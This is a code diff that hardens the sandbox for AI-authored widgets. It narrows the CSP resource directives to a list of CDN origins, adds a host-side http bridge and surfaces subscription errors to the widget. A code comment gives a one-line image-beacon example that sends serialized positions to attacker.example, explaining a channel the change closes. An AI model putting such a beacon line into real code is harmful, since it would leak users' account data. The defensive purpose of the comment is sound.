@@ -80,7 +80,8 @@ export function hash(s: string): string {
 
 // Bump when the static sandbox document changes in a way that should rebuild
 // already-mounted iframes during HMR or long-lived sessions.
-export const SANDBOX_VERSION = 'sandbox-v3'
+// v4: CSP resource directives narrowed from wildcard https to ASSET_ORIGINS.
+export const SANDBOX_VERSION = 'sandbox-v4'
 
 /** Structural iframe key: changes only when the widget code or the light/dark
  *  mode changes — those need a fresh document. The resolved theme COLORS are
@@ -102,21 +103,59 @@ export function frameKey(code: string, dark: boolean): string {
 // the host bridge (console forwarding, data requests, subscriptions), then boots
 // the widget code it receives via the 'init' message. `<\/script>` stays escaped
 // so it survives both SFC and bundler parsing.
-// CSP egress lock. The opaque-origin sandbox already isolates the parent DOM,
-// cookies and storage, but the untrusted (AI-authored) module can still reach the
-// network. `connect-src 'none'` blocks the silent exfiltration channels —
-// fetch / XMLHttpRequest / WebSocket / EventSource / sendBeacon — without
-// breaking widgets: all market data crosses via postMessage (not subject to CSP),
-// and CDN module imports are governed by script-src (https:/data:), not
-// connect-src. Resource loads (script/style/img/font) stay permissive so existing
-// widgets keep working; a stricter per-origin allowlist (to also close
-// image/script-URL beacons) is a follow-up that needs per-widget testing.
+// CSP egress lock. The opaque-origin sandbox already isolates the parent DOM, cookies and
+// storage, but the untrusted (AI-authored) module can still reach the network.
+// `connect-src 'none'` blocks fetch / XMLHttpRequest / WebSocket / EventSource / sendBeacon;
+// data still crosses via postMessage (which CSP does not govern), and an arbitrary public
+// endpoint is reachable through ctx.data.http() on the HOST.
+//
+// The per-origin allowlist below is the follow-up this comment used to defer: resource loads
+// are no longer wildcard https, which is what closed the image/script-URL beacon channels.
+/**
+ * Origins a widget may LOAD CODE OR ASSETS from.
+ *
+ * The egress lock was previously closed in the wrong direction: `connect-src 'none'` blocked
+ * the one channel a legitimate widget needs (a JSON request), while `script-src`/`img-src`
+ * stayed wildcard `https:`. So AI-authored code could not fetch a public API, but it COULD
+ * exfiltrate anything it had been handed — account balances, open positions, SQL rows, vector
+ * payloads — with a single line:
+ *
+ *     new Image().src = 'https://attacker.example/?d=' + encodeURIComponent(JSON.stringify(positions))
+ *
+ * or by importing a remote script from any https origin. Every directive that mattered for
+ * safety was open, and the one that mattered for function was shut.
+ *
+ * These are the module CDNs the codegen prompt actually tells the model to use, and they are
+ * the same list scanWidgetCode treats as "loading code, not fetching data" — kept in one place
+ * so the two cannot drift. Narrowing to them is only tractable now that ctx.data.http() exists
+ * as the sanctioned way to reach an arbitrary endpoint: before, a widget with a legitimate need
+ * had no alternative at all.
+ */
+const ASSET_ORIGINS = [
+  'https://esm.sh',
+  'https://cdn.jsdelivr.net',
+  'https://unpkg.com',
+  'https://cdn.skypack.dev',
+  'https://ga.jspm.io',
+  'https://esm.run',
+  // esm.sh and jsdelivr redirect module sub-requests to these.
+  'https://cdn.esm.sh',
+  'https://fonts.gstatic.com'
+].join(' ')
+
 const SANDBOX_CSP = [
   "default-src 'none'",
-  "script-src 'unsafe-inline' 'unsafe-eval' https: data: blob:",
-  "style-src 'unsafe-inline' https:",
-  'img-src data: https: blob:',
-  'font-src https: data:',
+  // 'unsafe-inline'/'unsafe-eval' stay: the widget module IS injected inline, and charting
+  // libraries compile expressions at runtime. What changes is WHERE code may come from.
+  `script-src 'unsafe-inline' 'unsafe-eval' ${ASSET_ORIGINS} data: blob:`,
+  `style-src 'unsafe-inline' ${ASSET_ORIGINS}`,
+  // data:/blob: cover canvas output and inline SVG, which is how widgets actually draw. An
+  // arbitrary remote image URL is an exfiltration channel, not a rendering need — media that
+  // genuinely has to be displayed goes through ctx.embed.media(), which the host validates.
+  `img-src data: blob: ${ASSET_ORIGINS}`,
+  `font-src data: ${ASSET_ORIGINS}`,
+  // Still 'none': widget code has no network of its own. Data comes through ctx (postMessage,
+  // which CSP does not govern), and arbitrary endpoints through ctx.data.http() on the host.
   "connect-src 'none'"
 ].join('; ')
 
@@ -171,6 +210,7 @@ const data = {
   upsert: (params) => request('upsert', params),
   delete: (params) => request('delete', params),
   feed: (params) => request('feed', params),
+  http: (params) => request('http', typeof params === 'string' ? { url: params } : params),
   subscribe: (params, cb) => {
     const subId = ++subSeq; subs.set(subId, cb);
     parent.postMessage({ __nexow:true, type:'data:subscribe', subId, params }, '*');
@@ -319,7 +359,13 @@ window.addEventListener('message', (e) => {
   else if (m.type === 'theme:update'){ setTheme(m.theme); themeCbs.forEach(cb => { try{ cb(currentTheme); }catch(e){ console.error(e); } }); }
   else if (m.type === 'data:resume'){ resumeCbs.forEach(cb => { try{ cb(); }catch(e){ console.error(e); } }); }
   else if (m.type === 'data:response' || m.type === 'embed:response'){ const p = pending.get(m.reqId); if(!p) return; pending.delete(m.reqId); m.error ? p.reject(new Error(m.error)) : p.resolve(m.result); }
-  else if (m.type === 'data:tick'){ const cb = subs.get(m.subId); if(!cb) return; if (m.error){ subs.delete(m.subId); console.error('Live data subscription failed: ' + m.error); } else cb(m.candle); }
+  // A terminal subscription error is delivered TO THE WIDGET as cb(null, error), not just
+  // logged. It used to dead-end in console.error, so a widget that only subscribes (no
+  // history() call) had no way to learn its stream had died: it rendered blank forever with
+  // no user-visible cause, and could not show the "Connect <provider>" message the codegen
+  // prompt asks it to. The second argument is additive, so existing one-arg callbacks are
+  // unaffected — they simply keep ignoring it.
+  else if (m.type === 'data:tick'){ const cb = subs.get(m.subId); if(!cb) return; if (m.error){ subs.delete(m.subId); try { cb(null, { message: String(m.error) }); } catch(e){ console.error(e); } console.error('Live data subscription failed: ' + m.error); } else cb(m.candle); }
   else if (m.type === 'bus:deliver'){ busDeliver(m.topic, m.payload); }
   else if (m.type === 'link:in'){ linkIn(m.from, m.topic, m.payload); }
 });
